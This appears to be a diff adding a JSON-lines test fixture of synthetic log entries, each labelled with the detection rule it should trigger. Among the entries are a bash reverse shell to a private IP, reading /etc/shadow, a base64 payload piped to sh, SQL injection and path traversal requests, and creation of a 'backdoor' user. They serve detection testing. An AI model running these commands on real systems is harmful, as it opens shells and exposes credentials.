@@ -1,0 +1,45 @@
+{"ts": 0, "source": "auth", "line": "Failed password for root from 10.0.0.5 port 22", "expected_rule": "DAC-001"}
+{"ts": 1, "source": "auth", "line": "Failed password for root from 10.0.0.5 port 22", "expected_rule": "DAC-001"}
+{"ts": 2, "source": "auth", "line": "Failed password for root from 10.0.0.5 port 22", "expected_rule": "DAC-001"}
+{"ts": 3, "source": "auth", "line": "Failed password for root from 10.0.0.5 port 22", "expected_rule": "DAC-001"}
+{"ts": 4, "source": "auth", "line": "Failed password for root from 10.0.0.5 port 22", "expected_rule": "DAC-001"}
+{"ts": 5, "source": "auth", "line": "Failed password for root from 10.0.0.5 port 22", "expected_rule": "DAC-001"}
+{"ts": 6, "source": "auth", "line": "Failed password for root from 10.0.0.5 port 22", "expected_rule": "DAC-001"}
+{"ts": 7, "source": "auth", "line": "Failed password for root from 10.0.0.5 port 22", "expected_rule": "DAC-001"}
+{"ts": 8, "source": "auth", "line": "Failed password for root from 10.0.0.5 port 22", "expected_rule": "DAC-001"}
+{"ts": 9, "source": "auth", "line": "Failed password for root from 10.0.0.5 port 22", "expected_rule": "DAC-001"}
+{"ts": 0, "source": "auth", "line": "sudo: bob : COMMAND=/bin/bash", "expected_rule": "DAC-002"}
+{"ts": 0, "source": "auth", "line": "useradd[991]: new user: name=backdoor, UID=1002", "expected_rule": "DAC-003"}
+{"ts": 0, "source": "web", "line": "GET /item?id=1 UNION SELECT user,pass FROM users 200", "expected_rule": "DAC-004"}
+{"ts": 0, "source": "web", "line": "GET /download?f=../../etc/passwd 200", "expected_rule": "DAC-005"}
+{"ts": 0, "source": "web", "line": "GET /.env HTTP/1.1 500", "expected_rule": "DAC-006"}
+{"ts": 0, "source": "web", "line": "GET / HTTP/1.1 200 sqlmap/1.7", "expected_rule": "DAC-007"}
+{"ts": 0, "source": "web", "line": "GET /admin123 HTTP/1.1 404 12", "expected_rule": "DAC-008"}
+{"ts": 1, "source": "web", "line": "GET /admin123 HTTP/1.1 404 12", "expected_rule": "DAC-008"}
+{"ts": 2, "source": "web", "line": "GET /admin123 HTTP/1.1 404 12", "expected_rule": "DAC-008"}
+{"ts": 3, "source": "web", "line": "GET /admin123 HTTP/1.1 404 12", "expected_rule": "DAC-008"}
+{"ts": 4, "source": "web", "line": "GET /admin123 HTTP/1.1 404 12", "expected_rule": "DAC-008"}
+{"ts": 5, "source": "web", "line": "GET /admin123 HTTP/1.1 404 12", "expected_rule": "DAC-008"}
+{"ts": 6, "source": "web", "line": "GET /admin123 HTTP/1.1 404 12", "expected_rule": "DAC-008"}
+{"ts": 7, "source": "web", "line": "GET /admin123 HTTP/1.1 404 12", "expected_rule": "DAC-008"}
+{"ts": 8, "source": "web", "line": "GET /admin123 HTTP/1.1 404 12", "expected_rule": "DAC-008"}
+{"ts": 9, "source": "web", "line": "GET /admin123 HTTP/1.1 404 12", "expected_rule": "DAC-008"}
+{"ts": 10, "source": "web", "line": "GET /admin123 HTTP/1.1 404 12", "expected_rule": "DAC-008"}
+{"ts": 11, "source": "web", "line": "GET /admin123 HTTP/1.1 404 12", "expected_rule": "DAC-008"}
+{"ts": 12, "source": "web", "line": "GET /admin123 HTTP/1.1 404 12", "expected_rule": "DAC-008"}
+{"ts": 13, "source": "web", "line": "GET /admin123 HTTP/1.1 404 12", "expected_rule": "DAC-008"}
+{"ts": 14, "source": "web", "line": "GET /admin123 HTTP/1.1 404 12", "expected_rule": "DAC-008"}
+{"ts": 15, "source": "web", "line": "GET /admin123 HTTP/1.1 404 12", "expected_rule": "DAC-008"}
+{"ts": 16, "source": "web", "line": "GET /admin123 HTTP/1.1 404 12", "expected_rule": "DAC-008"}
+{"ts": 17, "source": "web", "line": "GET /admin123 HTTP/1.1 404 12", "expected_rule": "DAC-008"}
+{"ts": 18, "source": "web", "line": "GET /admin123 HTTP/1.1 404 12", "expected_rule": "DAC-008"}
+{"ts": 19, "source": "web", "line": "GET /admin123 HTTP/1.1 404 12", "expected_rule": "DAC-008"}
+{"ts": 20, "source": "web", "line": "GET /admin123 HTTP/1.1 404 12", "expected_rule": "DAC-008"}
+{"ts": 21, "source": "web", "line": "GET /admin123 HTTP/1.1 404 12", "expected_rule": "DAC-008"}
+{"ts": 22, "source": "web", "line": "GET /admin123 HTTP/1.1 404 12", "expected_rule": "DAC-008"}
+{"ts": 23, "source": "web", "line": "GET /admin123 HTTP/1.1 404 12", "expected_rule": "DAC-008"}
+{"ts": 24, "source": "web", "line": "GET /admin123 HTTP/1.1 404 12", "expected_rule": "DAC-008"}
+{"ts": 0, "source": "process", "line": "bash -i >& /dev/tcp/10.0.0.9/4444 0>&1", "expected_rule": "DAC-009"}
+{"ts": 0, "source": "process", "line": "crontab -e by www-data", "expected_rule": "DAC-010"}
+{"ts": 0, "source": "process", "line": "cat /etc/shadow", "expected_rule": "DAC-011"}
+{"ts": 0, "source": "process", "line": "echo ZWNobyBoaQ== | base64 -d | sh", "expected_rule": "DAC-012"}
